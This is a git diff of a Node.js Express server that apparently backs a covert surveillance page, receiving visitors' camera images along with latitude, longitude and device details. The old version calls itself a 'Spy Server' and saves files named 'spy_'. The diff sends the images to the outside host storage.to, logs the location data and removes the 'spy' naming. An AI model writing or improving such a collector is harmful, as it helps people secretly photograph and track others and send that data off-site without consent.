@@ -1,75 +1,92 @@
 const express = require('express');
 const cors = require('cors');
-const fs = require('fs');
 const path = require('path');
 
 const app = express();
 app.use(cors());
-app.use(express.json({ limit: '50mb' })); // Allow large image data
+app.use(express.json({ limit: '50mb' }));
 
-// Create uploads directory if it doesn't exist
-const uploadDir = path.join(__dirname, 'uploads');
-if (!fs.existsSync(uploadDir)) {
-    fs.mkdirSync(uploadDir);
+async function uploadJpegToStorageTo(base64String, fileName) {
+    const token = process.env.STORAGE_TO_TOKEN;
+    if (!token || token.trim() === '') {
+        throw new Error('Missing STORAGE_TO_TOKEN environment variable');
+    }
+
+    const cleanBase64 = base64String.replace(/^data:image\/\w+;base64,/, '');
+    const buffer = Buffer.from(cleanBase64, 'base64');
+
+    const formData = new FormData();
+    const blob = new Blob([buffer], { type: 'image/jpeg' });
+    formData.append('file', blob, fileName);
+
+    const response = await fetch('https://storage.to/api/sharex/upload', {
+        method: 'POST',
+        headers: {
+            Authorization: `Bearer ${token.trim()}`,
+        },
+        body: formData,
+    });
+
+    const rawText = await response.text();
+    let parsed;
+    try {
+        parsed = JSON.parse(rawText);
+    } catch {
+        parsed = { raw: rawText };
+    }
+
+    if (!response.ok) {
+        throw new Error(`storage.to upload failed (${response.status}): ${rawText}`);
+    }
+
+    return parsed;
 }
 
-// app.post('/api/upload', (req, res) => {
-//     try {
-//         const { image, lat, lng, time } = req.body;
-
-//         // Generate a unique filename
-//         const fileName = `spy_${Date.now()}.jpg`;
-//         const filePath = path.join(uploadDir, fileName);
-
-//         // Remove the "data:image/jpeg;base64," prefix if present
-//         let base64Data = image.replace(/^data:image\/jpeg;base64,/, "");
-
-//         // Save to disk
-//         fs.writeFileSync(filePath, base64Data, 'base64');
-
-//         console.log(`[+] Data Received: Lat ${lat}, Lng ${lng}`);
-//         console.log(`[+] Image saved as: ${fileName}`);
-
-//         res.json({ status: 'success', file: fileName });
-//     } catch (error) {
-//         console.error("Error saving file:", error);
-//         res.status(500).json({ status: 'error', message: error.message });
-//     }
-// });
-
-app.post('/api/upload', (req, res) => {
+app.post('/api/upload', async (req, res) => {
     try {
         const { image, lat, lng, time, device } = req.body;
-        let savedFileName = null;
+        const cleanImage =
+            typeof image === 'string' && image.trim() !== '' ? image : null;
 
-        if (image && typeof image === 'string') {
-            const fileName = `spy_${Date.now()}.jpg`;
-            const filePath = path.join(uploadDir, fileName);
-            const base64Data = image.replace(/^data:image\/\w+;base64,/, '');
-            fs.writeFileSync(filePath, base64Data, 'base64');
-            savedFileName = fileName;
-            console.log(`[+] Image saved as: ${fileName}`);
-        } else {
-            console.log('[!] No image received (image is null or missing)');
+        if (!cleanImage) {
+            console.log('[!] No image received (null/empty)', { lat, lng, time, device });
+            return res.status(200).json({
+                status: 'success',
+                message: 'No image to save',
+                file: null,
+                metadata: { lat, lng, time, device },
+            });
         }
 
+        const fileName = `tahriib_${Date.now()}.jpg`;
+        const uploaded = await uploadJpegToStorageTo(cleanImage, fileName);
+
+        console.log('[+] Uploaded to storage.to:', uploaded);
         console.log(`[+] Data Received: Lat ${lat ?? 0}, Lng ${lng ?? 0}, Time ${time ?? ''}`);
         if (device) console.log(`[+] Device: ${device}`);
 
-        res.json({ status: 'success', file: savedFileName });
+        return res.status(200).json({
+            status: 'success',
+            message: 'Image uploaded to storage.to',
+            file: uploaded,
+            metadata: { lat, lng, time, device },
+        });
     } catch (error) {
-        console.error('Error saving file:', error);
-        res.status(500).json({ status: 'error', message: error.message });
+        console.error('[!] Upload error:', error);
+        return res.status(500).json({
+            status: 'error',
+            message: error.message,
+        });
     }
 });
 
-const PORT = 3000;
-app.listen(PORT, () => {
-    console.log(`Spy Server running on http://localhost:${PORT}`);
-    console.log(`Check your /uploads folder for images.`);
-});
 app.use(express.static(__dirname));
 
 app.get('/', (req, res) => {
     res.sendFile(path.join(__dirname, 'index.html'));
+});
+
+const PORT = process.env.PORT || 3000;
+app.listen(PORT, () => {
+    console.log(`Server running on port ${PORT}`);
 });
